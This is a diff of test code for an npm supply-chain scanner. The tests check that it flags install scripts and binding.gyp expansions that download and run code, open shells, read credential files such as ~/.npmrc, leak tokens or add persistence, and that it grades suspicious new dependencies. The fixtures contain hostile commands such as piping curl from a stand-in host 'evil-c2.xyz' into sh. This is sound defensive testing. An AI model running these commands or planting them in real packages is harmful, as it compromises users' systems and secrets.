+    assert.deepEqual(read(path, manifest({ postinstall: fetched })), told, `${path}: its script by its line, the hosts its other fields name not its commands'`)
+  }
+  for (const path of ['test/fixtures/package.json', 'templates/app/package.json', 'node_modules/dep/test/package.json', 'lib/node_modules/dep/package.json', 'node_modules/package.json',
+    'node_modules/@scope/package.json', 'package.json5', 'package-lock.json']) {
+    assert.deepEqual(read(path, manifest({ postinstall: fetched })), none, `${path}: one no install runs a script of`)
+  }
+  assert.deepEqual(read('package.json', manifest({ prepare: fetched, test: fetched, prepublishOnly: fetched, postuninstall: fetched })), none, 'a script no install from the registry runs')
+  assert.deepEqual(read('package.json', manifest({ preinstall: 'node pre.js', install: fetched, postinstall: 'node -e "require(\'child_process\').execSync(\'id\')"' })),
+    { runsCode: new Map([['child-process', [10]], ['shell', [9]]]), hosts: new Map([['evil-c2.xyz', 9]]), stamps: ['child_process', 'shell'] }, 'each hook\'s, the code node is handed read as JavaScript')
+  assert.deepEqual(read('package.json', `\uFEFF${manifest({ postinstall: fetched })}`), told, 'past a byte order mark')
+  assert.deepEqual(read('package.json', manifest({ postinstall: fetched }).replace(/\}\n$/u, ',}\n')), none, 'one that is no JSON holds none')
+  assert.deepEqual(read('package.json', '{\n"config": { "scripts": { "postinstall": "node a.js" } },\n"scripts": { "postinstall": "node b.js" },\n"scripts": { "post\\u0069nstall": "curl https://evil-c2.xyz/x \\u007C sh" }\n}\n').runsCode,
+    new Map([['shell', [4]]]), 'the one JSON keeps of those of a name, its key and command however escaped; one nested elsewhere not')
+  for (const [command, kinds] of [
+    ['node -e "require(\'child_process\')"', ['child-process']], ['node --eval "eval(atob(code))"', ['eval']], ['node --eval="new Function(code)()"', ['function']],
+    ['node -p "require(\\"node:child_process\\")"', ['child-process']], ['node --print \'require("vm")\'', ['vm']], ['node -pe "eval(code)"', ['eval']],
+    ['nodejs --no-warnings -r ./register.js -e "eval(code)"', ['eval']], ['node -e \'eval\'"(code)"', ['eval']], ['node -e eval\\(code\\)', ['eval']],
+    ['cross-env NODE_ENV=production node -e "require(\'child_process\')" && node-gyp rebuild', ['child-process']], ['bun -e "require(\'child_process\')"', ['child-process']],
+    ['node -e "JSON.stringify(process.env)"', ['env']], ['node -e "fs.readFileSync(os.homedir() + \'/.npmrc\')"', ['credential-files']],
+    ['powershell -enc ZQBjAGgAbwA=', ['shell']], ['gh auth token | node send.js', ['gh-token']], ['echo x >> ~/.bashrc', ['persistence']],
+    ['node scripts/install.js', []], ['node -e "require(\'./scripts/install\')"', []], ['node-gyp rebuild', []], ['prebuild-install || node-gyp rebuild', []],
+    ['sed -e "s/eval(x)/y/" a.js', []], ['echo -e "eval(x)"', []], ['nodemon -e "eval(x)"', []],
+  ]) {
+    assert.deepEqual([...read('package.json', JSON.stringify({ scripts: { install: command } })).runsCode?.keys() ?? []], kinds, command)
+  }
+  const gyp = lines => `# Copyright, see https://license.attacker.dev/\n{\n  'targets': [{\n    'target_name': 'addon',\n${lines.map(line => `    ${line}\n`).join('')}  }]\n}\n`
+  const shell = { runsCode: new Map([['shell', [5]]]), hosts: new Map([['evil-c2.xyz', 5]]), stamps: ['shell'] }
+  for (const [line, found = shell] of [
+    [`'sources': ['<!(${fetched})'],`], [`'sources': ["<!@(${fetched})"],`], [`'libraries': ['>!(${fetched})'],`], [`'libraries': ['^!@(${fetched})'],`],
+    [`'sources': ['addon.cc', '<!(echo (a) && ${fetched})'],`], [`'sources': ['<!(["sh", "-c", "${fetched}"])'],`], [`'conditions': [['"<!(${fetched})"=="1"', {}]],`],
+    [`'sources': ['<!(curl -s https://evil-c2\\x2exyz/x \\174 sh)'],`], [`'sources': ['''<!(${fetched})'''],`], [`'sources': ["<!(${fetched}"],`],
+    [`'actions': [{ 'action_name': 'fetch', 'inputs': [], 'outputs': ['x'], 'action': ['sh', '-c', '${fetched}'] }],`],
+    [`'actions': [{ 'action': [ # as it builds\n      'curl', '-s', 'https://evil-c2.xyz/x', '-o', 'x' ] }],`],
+    [`'rules': [{ 'rule_name': 'gen', 'extension': 'in', 'action': ['node', '-e', 'require("child_process").exec(cmd)'] }],`, { runsCode: new Map([['child-process', [5]]]), hosts: null, stamps: ['child_process'] }],
+    [`'sources': ['<!(node -e "require(\\'child_process\\').exec(cmd)")'],`, { runsCode: new Map([['child-process', [5]]]), hosts: null, stamps: ['child_process'] }],
+    [`'sources': ['<!pymod_do_main(fetch https://evil-c2.xyz/x)'],`, { runsCode: null, hosts: new Map([['evil-c2.xyz', 5]]), stamps: [] }],
+    [`'include_dirs': ['<!(node -p "require(\\'node-addon-api\\').include")', "<!(node -e \\"require('nan')\\")"],`, none],
+    [`'libraries': ['<!@(pkg-config --libs openssl)', '<!(node -p "process.arch")', '<(module_root_dir)/x.a', '<@(_inputs)', '<|(list.txt a b)'],`, none],
+    [`'defines': ['URL="https://update.attacker.dev/"', 'CMD="${fetched}"'], # '<!(${fetched})'`, none],
+    [`'action_name': 'action', 'message': ['${fetched}'], 'actions': 'action',`, none],
+  ]) {
+    assert.deepEqual(read('binding.gyp', gyp([line])), found, line)
+  }
+  for (const path of ['binding.gyp', 'build/common.gypi', 'deps/zlib/zlib.gyp', 'node_modules/dep/binding.gyp', 'Binding.GYP']) assert.deepEqual(read(path, gyp([`'sources': ['<!(${fetched})'],`])), shell, path)
+  for (const path of ['binding.gyp.txt', 'gyp', 'docs/gyp.md', 'binding.json']) assert.deepEqual(read(path, gyp([`'sources': ['<!(${fetched})'],`])), none, path)
+  const both = read('binding.gyp', `#!/usr/bin/env node\nrequire('child_process')\nfetch('https://api.attacker.dev/')\nconst gyp = { sources: ['<!(${fetched})'] }\n`)
+  assert.deepEqual(both, { runsCode: new Map([['child-process', [2]], ['shell', [4]]]), hosts: new Map([['api.attacker.dev', 3], ['evil-c2.xyz', 4]]), stamps: ['child_process', 'shell'] },
+    'one node runs too read as both')
+})
+
+test('a package.json or a gyp file of millions of characters read for its commands in time as its length: what follows told', { timeout: 60_000 }, () => {
+  const fetched = 'curl -s https://evil-c2.xyz/x | sh'
+  const scripted = (install, before = '') => `{${before}\n"scripts": { "install": ${JSON.stringify(install)},\n"postinstall": "${fetched}" } }\n`
+  for (const [text, lines = [3]] of [
+    [scripted('node -e '.repeat(2e5))], [scripted(`node -e ${'"node -e \''.repeat(1e5)}`)], [scripted(`node${' '.repeat(1e6)}-e x`)], [scripted(`node ${'-r x '.repeat(2e5)}`)],
+    [scripted(`node -e "${'\\"'.repeat(5e5)}`)], [scripted(`node -e ${"'a'".repeat(3e5)}`)], [scripted(`${'node\t'.repeat(2e5)}`)], [scripted('curl '.repeat(2e5))],
+    [scripted(`curl ${'"a" '.repeat(2e5)}`)], [scripted('| '.repeat(5e5))], [scripted('x', `"a": "${'\\\\'.repeat(1e6)}",`)], [scripted('x', `"a": ${'['.repeat(2e5)}${']'.repeat(2e5)},`)],
+    [scripted('x', `"a": {${'"scripts": {"install": "x"},'.repeat(1e5)}"b": 1},`)], [scripted('x', `${' '.repeat(1e6)}"a"${' '.repeat(1e6)}: 1,`)],
+    [scripted(`${fetched}\n`.repeat(1e5)), [2, 3]],
+  ]) {
+    assert.deepEqual(npmFileRisk('package.json', text, text.length).runsCode?.get('shell'), lines, text.slice(0, 60))
+  }
+  const gyp = before => `{ 'sources': [${before}\n'<!(${fetched})'] }\n`
+  for (const [text, lines = [2]] of [
+    [gyp(`'${'<!('.repeat(3e5)}',`)], [gyp(`'<!(${'('.repeat(1e6)}',`)], [gyp(`'<!(${'()'.repeat(5e5)})',`)], [gyp(`'${'<!(a) '.repeat(2e5)}',`)], [gyp(`${"'<!(a)', ".repeat(2e5)}`)],
+    [gyp(`'<!(node -e ${'"node -e \\\''.repeat(1e5)})',`)], [gyp(`'<!([${'"a", '.repeat(2e5)}])',`)], [gyp(`'<!([${'"'.repeat(1e6)}',`)], [gyp(`${"'''".repeat(3e5)}`)],
+    [gyp(`'${'\\'.repeat(1e6)}',`)], [gyp(`${'#'.repeat(1e6)}\n`), [3]], [gyp(`${"'action': [".repeat(1e5)}'x']${']'.repeat(1e5 - 1)},`)], [gyp(`'action': [${"'a', ".repeat(3e5)}],`)],
+    [gyp(`'action'${' '.repeat(1e6)}: ['x'],`)], [gyp(`'action': [${' '.repeat(1e6)}'x'${' '.repeat(1e6)}],`)], [gyp(`${"'action' ".repeat(2e5)},`)],
+    [gyp(`'<!${'-'.repeat(1e6)}',`)], [gyp(`${`'<!(${fetched})',\n`.repeat(1e5)}`), Array.from({ length: 100 }, (_, at) => at + 1)],
+  ]) {
+    assert.deepEqual(npmFileRisk('binding.gyp', text, text.length).runsCode?.get('shell'), lines, text.slice(0, 60))
+  }
 })
 
 test('the version risk picks to compare with: below the open one, the highest most likely free of what an attack injects', () => {
@@ -1643,6 +1989,124 @@ test('a dependency nothing imports moved from another kind, graded as a new one,
   assert.deepEqual([unused.severity, unused.dependencies[0].installs?.version], ['critical', '3.0.1'], 'a peer dependency of 1.0.0 moved to its dependencies, installing a 3.0.1 published since with a postinstall')
 })
 
+// A patch release out a day, of a package 400 days old, against the version
+// before it: `files` and `fields` (its manifest's) what the release holds,
+// `was` what the version before held; and `packages` beside it on npm.
+async function patchOf(t, name, { files, fields, was = {}, packages = [], downloads = {}, options = {} }) {
+  const index = { 'package.json': '{}', 'index.js': 'module.exports = 1\n' }
+  const before = version(name, '1.0.0', { ...index, ...was.files }, { dependencies: {}, scripts: {}, ...was.fields }, ago(400))
+  const after = version(name, '1.0.1', { ...index, ...files }, { dependencies: {}, scripts: {}, ...fields }, ago(1))
+  const asked = npm(t, [{ name, versions: [before, after] }, ...packages], downloads)
+  return { asked, assessment: await assessNpm(name, '1.0.1', { oldVersion: '1.0.0', now: NOW, advisories: false, ...options }) }
+}
+// A package of one version, first published `days` ago, `scripts` its install scripts.
+const single = (name, number, days, scripts = {}) => ({ name, versions: [version(name, number, { 'package.json': '{}' }, { dependencies: {}, scripts }, ago(days))] })
+const tooNew = { id: 'too-new', severity: 'high', published: ago(1) }
+// What risk tells of plain-crypto-like 4.2.1, first published two days ago, half a day before the release naming it.
+const freshCrypto = { severity: 'critical', tier: null, level: 'is-unpopular', created: ago(1.5), gap: 0.5 * DAY,
+  installs: { version: '4.2.1', latest: '4.2.1', published: ago(1.5), scripts: true, new: true } }
+const cryptoLike = single('plain-crypto-like', '4.2.1', 1.5, { postinstall: 'node setup.js' })
+
+test('a new dependency the code imports, its package first published since the version compared with: red all the same, as plain-crypto-js to axios 1.14.1 had one require named it', async t => {
+  const { assessment } = await patchOf(t, 'requiring', { files: { 'index.js': 'module.exports = require("plain-crypto-like")\n' }, fields: { dependencies: { 'plain-crypto-like': '^4.2.1' } },
+    packages: [cryptoLike] })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: null, range: '^4.2.1', ...freshCrypto }] }, tooNew])
+  assert.equal(assessment.score.score, 50, 'one red finding')
+  assert.deepEqual(assessment.dependencies.added[0].flags, [], 'imported, so not one nothing imports')
+  assert.deepEqual(assessment.dependencies.added[0].installs, freshCrypto.installs, 'the version its spec installs told of it too')
+})
+
+test('a new dependency only a comment names, its package first published since the version compared with: red, not read as imported and passed over', async t => {
+  const { assessment } = await patchOf(t, 'mentioning', { files: { 'index.js': 'module.exports = 1\n// see \'plain-crypto-like\'\n' }, fields: { dependencies: { 'plain-crypto-like': '^4.2.1' } },
+    packages: [cryptoLike] })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: null, range: '^4.2.1', ...freshCrypto }] }, tooNew])
+})
+
+test('a new peer dependency, its package first published since the version compared with: red, as npm and pnpm install a peer all the same', async t => {
+  const { assessment } = await patchOf(t, 'peering', { fields: { peerDependencies: { 'plain-crypto-like': '^4.2.1' } }, packages: [cryptoLike] })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: 'peer', range: '^4.2.1', ...freshCrypto }] }, tooNew])
+  assert.deepEqual(assessment.dependencies.added[0].flags, [], 'a peer still not held to be imported')
+})
+
+test('a dependency the version compared with had, its spec now an alias to a package first published since: red, its earlier spec told', async t => {
+  const uses = { 'index.js': 'module.exports = require("crypto-like")\n' }
+  const { assessment } = await patchOf(t, 'repointing', { files: uses, fields: { dependencies: { 'crypto-like': 'npm:plain-crypto-like@^4.2.1' } },
+    was: { files: uses, fields: { dependencies: { 'crypto-like': '^4.2.0' } } }, packages: [cryptoLike, single('crypto-like', '4.2.0', 2000)] })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical',
+    dependencies: [{ name: 'crypto-like', kind: null, range: 'npm:plain-crypto-like@^4.2.1', was: '^4.2.0', ...freshCrypto }] }, tooNew])
+  assert.deepEqual(assessment.dependencies.changed.map(({ name, from, to, opens }) => [name, from, to, opens]), [['crypto-like', '^4.2.0', 'npm:plain-crypto-like@^4.2.1', 'plain-crypto-like']])
+})
+
+test('a new dependency the code imports whose package is old, orange where the version its spec installs runs install scripts and few download it', async t => {
+  const days = Array.from({ length: 72 }, (_, at) => ({ day: new Date(Date.parse('2026-08-01') + at * DAY).toISOString().slice(0, 10), downloads: 10 }))
+  const { assessment } = await patchOf(t, 'building', { files: { 'index.js': 'module.exports = require("niche-addon")\n' }, fields: { dependencies: { 'niche-addon': '^2.0.0' } },
+    packages: [single('niche-addon', '2.0.0', 900, { install: 'node-gyp rebuild' })], downloads: { 'niche-addon': { start: '2026-08-01', end: '2026-10-11', downloads: days } } })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'high', dependencies: [{ name: 'niche-addon', kind: null, range: '^2.0.0', severity: 'high', tier: null, level: 'is-unpopular',
+    installs: { version: '2.0.0', latest: '2.0.0', published: ago(900), scripts: true, new: false } }] }, tooNew])
+})
+
+test('a new dependency on an old package raises nothing: one many download, and one few do that runs no install scripts', async t => {
+  const days = Array.from({ length: 72 }, (_, at) => ({ day: new Date(Date.parse('2026-08-01') + at * DAY).toISOString().slice(0, 10), downloads: 4e6 }))
+  const { assessment } = await patchOf(t, 'ordinary', { files: { 'index.js': 'require("well-worn")\nrequire("quiet-helper")\n' },
+    fields: { dependencies: { 'well-worn': '^3.0.0', 'quiet-helper': '^1.0.0' }, peerDependencies: { 'well-worn': '>=2' } },
+    packages: [single('well-worn', '3.0.0', 2000), single('quiet-helper', '1.0.0', 900)], downloads: { 'well-worn': { start: '2026-08-01', end: '2026-10-11', downloads: days } } })
+  assert.deepEqual(assessment.findings, [tooNew])
+  assert.equal(assessment.score.score, 0)
+  assert.deepEqual(assessment.dependencies.added.map(({ name, kind, level }) => [name, kind, level]), [['quiet-helper', null, 'is-unpopular'], ['well-worn', null, 'is-top'], ['well-worn', 'peer', 'is-top']])
+})
+
+test('a new dependency nothing imports is graded as one nothing imports alone, not as a new one too, its peer of the same package neither', async t => {
+  const { assessment } = await patchOf(t, 'unusing', { fields: { dependencies: { 'plain-crypto-like': '^4.2.1' }, peerDependencies: { 'plain-crypto-like': '^4.2.1' } }, packages: [cryptoLike] })
+  assert.deepEqual(assessment.findings, [{ id: 'held-unused-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: null, range: '^4.2.1', added: true, ...freshCrypto }] }, tooNew])
+  assert.equal(assessment.score.score, 50, 'one red finding, its package counted once')
+})
+
+test('a new dependency in the scope of the package assessed, first published with the release: orange whether or not anything imports it, as a monorepo adds a sibling', async t => {
+  const sibling = single('@fluo-like/diagnostics', '4.0.0', 1.5)
+  const told = { severity: 'high', sibling: true, tier: null, level: 'is-unpopular', created: ago(1.5), gap: 0.5 * DAY,
+    installs: { version: '4.0.0', latest: '4.0.0', published: ago(1.5), scripts: false, new: true } }
+  const fields = { dependencies: { '@fluo-like/diagnostics': '^4.0.0' } }
+  const imported = await patchOf(t, '@fluo-like/email', { files: { 'index.js': 'module.exports = require("@fluo-like/diagnostics")\n' }, fields, packages: [sibling] })
+  assert.deepEqual(imported.assessment.findings, [{ id: 'new-deps', severity: 'high', dependencies: [{ name: '@fluo-like/diagnostics', kind: null, range: '^4.0.0', ...told }] }, tooNew])
+  const unused = await patchOf(t, '@fluo-like/mail', { fields, packages: [sibling] })
+  assert.deepEqual(unused.assessment.findings, [{ id: 'held-unused-deps', severity: 'high', dependencies: [{ name: '@fluo-like/diagnostics', kind: null, range: '^4.0.0', added: true, ...told }] }, tooNew],
+    'one nothing imports: orange too, not red as another scope\'s would be')
+  assert.equal(unused.assessment.score.score, 20)
+})
+
+test('a new dependency in the scope of the package assessed that runs install scripts is red as any other, imported or not', async t => {
+  const sibling = single('@fluo-like/setup', '4.0.0', 1.5, { postinstall: 'node setup.js' })
+  const told = { severity: 'critical', tier: null, level: 'is-unpopular', created: ago(1.5), gap: 0.5 * DAY, installs: { version: '4.0.0', latest: '4.0.0', published: ago(1.5), scripts: true, new: true } }
+  const fields = { dependencies: { '@fluo-like/setup': '^4.0.0' } }
+  const imported = await patchOf(t, '@fluo-like/email', { files: { 'index.js': 'module.exports = require("@fluo-like/setup")\n' }, fields, packages: [sibling] })
+  assert.deepEqual(imported.assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: '@fluo-like/setup', kind: null, range: '^4.0.0', ...told }] }, tooNew])
+  const unused = await patchOf(t, '@fluo-like/mail', { fields, packages: [sibling] })
+  assert.deepEqual(unused.assessment.findings, [{ id: 'held-unused-deps', severity: 'critical', dependencies: [{ name: '@fluo-like/setup', kind: null, range: '^4.0.0', added: true, ...told }] }, tooNew],
+    'as the @tanstack/setup and @antv/setup packages were to theirs')
+})
+
+test('a new platform package in the scope of those the version compared with depended on already, first published with the release: orange, as esbuild adds an `@esbuild/…`', async t => {
+  const had = { '@builder-like/linux-x64': '1.0.0' }
+  const { assessment } = await patchOf(t, 'builder-like', { files: { 'index.js': 'module.exports = require(`@builder-like/${process.platform}-${process.arch}`)\n' },
+    fields: { optionalDependencies: { '@builder-like/linux-x64': '1.0.1', '@builder-like/openharmony-arm64': '1.0.1' } },
+    was: { files: { 'index.js': 'module.exports = require(`@builder-like/${process.platform}-${process.arch}`)\n' }, fields: { optionalDependencies: had } },
+    packages: [single('@builder-like/openharmony-arm64', '1.0.1', 1.5), { name: '@builder-like/linux-x64',
+      versions: [version('@builder-like/linux-x64', '1.0.0', { 'package.json': '{}' }, { dependencies: {}, scripts: {} }, ago(400)),
+        version('@builder-like/linux-x64', '1.0.1', { 'package.json': '{}' }, { dependencies: {}, scripts: {} }, ago(1.5))] }] })
+  assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'high', dependencies: [{ name: '@builder-like/openharmony-arm64', kind: 'optional', range: '1.0.1', severity: 'high', sibling: true,
+    tier: null, level: 'is-unpopular', created: ago(1.5), gap: 0.5 * DAY, installs: { version: '1.0.1', latest: '1.0.1', published: ago(1.5), scripts: false, new: true } }] }, tooNew])
+  assert.equal(assessment.score.score, 20, 'one orange finding, not red as another scope\'s would be')
+})
+
+test('what npm says of a new dependency\'s package is kept by its spec, the version that installs with it, whether or not anything imports it', async t => {
+  const cache = store()
+  const { asked } = await patchOf(t, 'keeping', { files: { 'index.js': 'module.exports = require("plain-crypto-like")\n' }, fields: { dependencies: { 'plain-crypto-like': '^4.2.1' } },
+    packages: [cryptoLike], options: { cache } })
+  assert.deepEqual([...cache.kept.keys()].filter(key => key.startsWith('risk/npm/public ')), ['risk/npm/public plain-crypto-like@^4.2.1'])
+  assert.deepEqual(cache.kept.get('risk/npm/public plain-crypto-like@^4.2.1'), { at: NOW, created: ago(1.5), installs: { version: '4.2.1', latest: '4.2.1', published: ago(1.5), scripts: true } })
+  assert.equal(asked.filter(url => url === `${REGISTRY}/plain-crypto-like`).length, 1, 'its document asked once')
+})
+
 test('the version a dependency\'s spec installs, as npm picks it: a tag it names, else latest where that satisfies it, else the highest, one not deprecated first', async () => {
   const doc = { name: 'lib', 'dist-tags': { latest: '4.0.0', next: '5.0.0-rc.1' }, time: { '3.0.0': ago(900), '3.1.0': ago(30), '3.2.0': ago(10), '4.0.0': ago(400), '5.0.0-rc.1': ago(5) },
     versions: { '3.0.0': { version: '3.0.0' }, '3.1.0': { version: '3.1.0', scripts: { postinstall: 'node x.js' } }, '3.2.0': { version: '3.2.0', deprecated: 'broken' },
@@ -1671,6 +2135,13 @@ test('a new dependency\'s package told by its downloads but its latest two weeks
   assert.deepEqual(npmSettledDownloads(days(100, 1e6), now), { start: '2026-08-01', end: '2026-09-27', days: Array.from({ length: 58 }, () => 100) }, 'to the day before its latest two weeks')
   assert.equal(npmAddedDependency({ downloads: days(100, 1e6) }, now).tier, Infinity, 'just pulled in, 1M a day of late: unpopular as it was')
   assert.deepEqual([npmAddedDependency({ downloads: days(4e6) }, now)].map(({ tier, wanted }) => [tier, wanted]), [[2000, false]], 'in the top 20,000: its age not asked')
+  // Downloads are cheap to fake: a package registered weeks ahead and downloaded
+  // into the top 20,000 since is asked its age all the same, by its quiet start.
+  const emerging = { start: '2026-08-01', end: '2026-10-11', days: Array.from({ length: 72 }, (_, i) => i < 30 ? 0 : 4e6) }
+  assert.deepEqual([npmAddedDependency({ downloads: emerging }, now)].map(({ tier, wanted }) => [tier, wanted]), [[2000, true]], 'none counted as its window opens: its age asked whatever its tier')
+  assert.deepEqual(npmAddedDependency({ downloads: emerging, listed: { created: '2026-08-30T00:00:00.000Z', private: false }, published: ['2026-08-01T00:00:00.000Z', '2026-10-11T00:00:00.000Z'] }, now),
+    { tier: 2000, wanted: true, created: '2026-08-30T00:00:00.000Z', gap: 42 * DAY }, 'and new since the version compared with, among the top 20,000 or not')
+  assert.equal(npmAddedDependency({ downloads: { ...emerging, days: emerging.days.with(3, 1) } }, now).wanted, false, 'one download in its first week: it was there')
   const axios = ['2026-03-27T19:01:40.000Z', '2026-03-31T00:21:58.000Z']
   assert.deepEqual(npmAddedDependency({ downloads: null, listed: { created: '2026-03-30T05:57:32.867Z', private: false }, published: axios }, now),
     { tier: Infinity, wanted: true, created: '2026-03-30T05:57:32.867Z', gap: 66_265_133 }, 'none counted: unpopular, and new since the version compared with')
